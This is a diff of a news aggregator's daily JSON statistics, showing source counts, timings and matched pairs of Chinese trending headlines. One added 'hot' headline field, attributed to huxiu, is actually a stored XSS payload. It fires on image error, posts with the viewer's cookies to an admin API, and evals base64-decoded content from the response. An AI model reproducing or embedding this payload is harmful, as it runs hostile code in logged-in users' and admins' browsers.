@@ -4,25 +4,25 @@
   "successful": 4,
   "empty": 1,
   "failed": 0,
-  "item_count": 538,
+  "item_count": 503,
   "sources": [
     {
       "source": "RSS Feeds",
       "status": "success",
-      "item_count": 448,
-      "duration_sec": 88.51
+      "item_count": 430,
+      "duration_sec": 98.21
     },
     {
       "source": "Google News",
       "status": "success",
-      "item_count": 73,
-      "duration_sec": 9.56
+      "item_count": 66,
+      "duration_sec": 13.14
     },
     {
       "source": "Bilibili",
       "status": "success",
-      "item_count": 17,
-      "duration_sec": 1.02
+      "item_count": 7,
+      "duration_sec": 0.36
     },
     {
       "source": "YouTube",
@@ -31,46 +31,70 @@
       "duration_sec": 0.0
     }
   ],
-  "date": "2026-12-18",
+  "date": "2026-12-19",
   "fulltext_fill": {
     "version": "fulltext-fill-v1",
-    "hotlist_short": 349,
-    "short_total": 473,
+    "hotlist_short": 344,
+    "short_total": 446,
     "filled_hotlist": 4,
-    "pool": 65,
-    "filled": 4,
+    "pool": 57,
+    "filled": 7,
     "pairs": [
       {
-        "hot": "三张图读懂中央农村工作会议",
-        "hot_src": "头条热榜",
-        "src": "澎湃·热闻",
-        "title": "中央农村工作会议在京召开，习近平对做好“三农”工作作出重要指示",
-        "title_cov": 0.583,
-        "body_cov": 0.583
-      },
-      {
-        "hot": "我国又一重复使用火箭验证垂直起降",
-        "hot_src": "头条热榜",
-        "src": "澎湃·热闻",
-        "title": "智神星一号火箭垂直起降技术验证飞行试验成功，飞行高度5公里",
-        "title_cov": 0.333,
-        "body_cov": 0.6
-      },
-      {
-        "hot": "中央农村工作会议在京召开 习近平对做好“三农”工作作出重要指示",
+        "hot": "中方决定：自12月20日起，对原产于美国、韩国和欧盟的进口三元乙丙橡胶继续征收反倾销税，实施期限为5年",
         "hot_src": "微信24h热文榜",
         "src": "澎湃·热闻",
-        "title": "中央农村工作会议在京召开，习近平对做好“三农”工作作出重要指示",
-        "title_cov": 1.0,
-        "body_cov": 1.0
+        "title": "商务部：对美韩欧进口三元乙丙橡胶反倾销措施延长5年",
+        "title_cov": 0.27,
+        "body_cov": 0.892
       },
       {
-        "hot": "梁杰财葬礼",
-        "hot_src": "微博热搜榜",
+        "hot": "王毅发布中方支持世界人工智能合作组织发展务实举措",
+        "hot_src": "财联社电报",
+        "src": "财联社电报",
+        "title": "王毅出席世界人工智能合作组织理事会全体会议",
+        "title_cov": 0.455,
+        "body_cov": 0.682
+      },
+      {
+        "hot": "澳门开通首条国产大飞机C919定期商业航线",
+        "hot_src": "财联社电报",
         "src": "澎湃·热闻",
-        "title": "12岁与17岁的法律分野，难以认定的仇恨犯罪：梁杰财案拷问美国司法",
-        "title_cov": 0.5,
-        "body_cov": 0.5
+        "title": "国产大飞机新开沪澳航线，首航由全球首架空地互联版C919执飞",
+        "title_cov": 0.375,
+        "body_cov": 0.75
+      },
+      {
+        "hot": "刚刚，Gemini Helium来了",
+        "hot_src": "36氪24小时热榜",
+        "src": "爱范儿",
+        "title": "Gemini 又上新了，人人可用的新模型再次刷新 AI 斩杀线",
+        "title_cov": 0.25,
+        "body_cov": 0.75
+      },
+      {
+        "hot": "澳门开通首条国产大飞机C919定期商业航线 - 新华网",
+        "hot_src": "google_news",
+        "src": "澎湃·热闻",
+        "title": "国产大飞机新开沪澳航线，首航由全球首架空地互联版C919执飞",
+        "title_cov": 0.333,
+        "body_cov": 0.667
+      },
+      {
+        "hot": "澳门开通首条国产大飞机C919定期商业航线 - 央视网",
+        "hot_src": "google_news",
+        "src": "澎湃·热闻",
+        "title": "国产大飞机新开沪澳航线，首航由全球首架空地互联版C919执飞",
+        "title_cov": 0.333,
+        "body_cov": 0.667
+      },
+      {
+        "hot": "上海浦东持续构建人才创新生态 助力青年创新创业 - 新浪财经",
+        "hot_src": "google_news",
+        "src": "中新网·社会",
+        "title": "上海浦东持续构建人才创新生态 助力青年创新创业",
+        "title_cov": 0.864,
+        "body_cov": 0.864
       }
     ]
   },
@@ -80,7 +104,27 @@
     "direct_failed": 30,
     "direct_pairs": [
       {
-        "hot": "48港元到2.5港元，椰子水第一股“打0.5折”",
+        "hot": "今年退市股票数量31只超过去年，“面值退市”年末集中触发",
+        "src": "第一财经",
+        "host": "www.yicai.com"
+      },
+      {
+        "hot": "打马赛克也不安全了？记者实测：AI用22分钟破解聊天记录",
+        "src": "第一财经",
+        "host": "www.yicai.com"
+      },
+      {
+        "hot": "347万人明天考研 大多数985高校已本研倒挂",
+        "src": "第一财经",
+        "host": "www.yicai.com"
+      },
+      {
+        "hot": "晚间公告丨12月14日这些公告有看头",
+        "src": "第一财经",
+        "host": "www.yicai.com"
+      },
+      {
+        "hot": "居民部门“多存少贷”持续缩表，稳楼市政策能否扭转预期",
         "src": "第一财经",
         "host": "www.yicai.com"
       },
@@ -95,41 +139,21 @@
         "host": "www.yicai.com"
       },
       {
-        "hot": "华为最新发文：昇腾发货量突破百万，未来五年有望十倍增长",
-        "src": "第一财经",
-        "host": "www.yicai.com"
+        "hot": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
+        "src": "虎嗅",
+        "host": "www.huxiu.com"
       },
       {
-        "hot": "晚间公告丨12月14日这些公告有看头",
-        "src": "第一财经",
-        "host": "www.yicai.com"
-      },
-      {
-        "hot": "靠前发力保持明年经济平稳运行，国常会重磅部署",
-        "src": "第一财经",
-        "host": "www.yicai.com"
-      },
-      {
-        "hot": "无情的算法和傲慢的盒马",
+        "hot": "意外，意外，太意外",
         "src": "虎嗅网热文",
         "host": "www.huxiu.com"
       },
       {
-        "hot": "香港楼市为何一个月变天？",
-        "src": "虎嗅网热文",
-        "host": "www.huxiu.com"
-      },
-      {
-        "hot": "被杀的53岁站街女，养出了三个不孝女？",
-        "src": "虎嗅网热文",
-        "host": "www.huxiu.com"
-      },
-      {
-        "hot": "南方周末的这个文章，说上几句",
+        "hot": "宗馥莉三步“掏空”娃哈哈",
         "src": "虎嗅网热文",
         "host": "www.huxiu.com"
       }
     ]
   },
-  "analyzed": 538
+  "analyzed": 503
 }
